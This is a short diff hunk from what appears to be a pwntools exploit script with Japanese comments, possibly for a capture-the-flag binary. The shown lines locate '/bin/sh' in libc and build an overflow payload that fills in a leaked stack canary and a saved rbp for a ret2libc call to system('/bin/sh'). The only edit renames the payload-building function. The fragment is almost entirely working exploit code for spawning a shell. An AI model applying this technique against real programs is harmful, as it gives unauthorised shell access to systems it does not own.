@@ -86,7 +86,7 @@ def attempt(libc):
     binsh = next(libc.search(b"/bin/sh\x00"))
 
     # 3) 正しいカナリアを埋めて溢れさせ、ret2libc system("/bin/sh")
-    payload = flat(
+    payload = flat_arch(
         b"A" * OFF_CANARY,
         p64(canary),
         p64(libc.address),            # saved rbp（有効な可読アドレス）
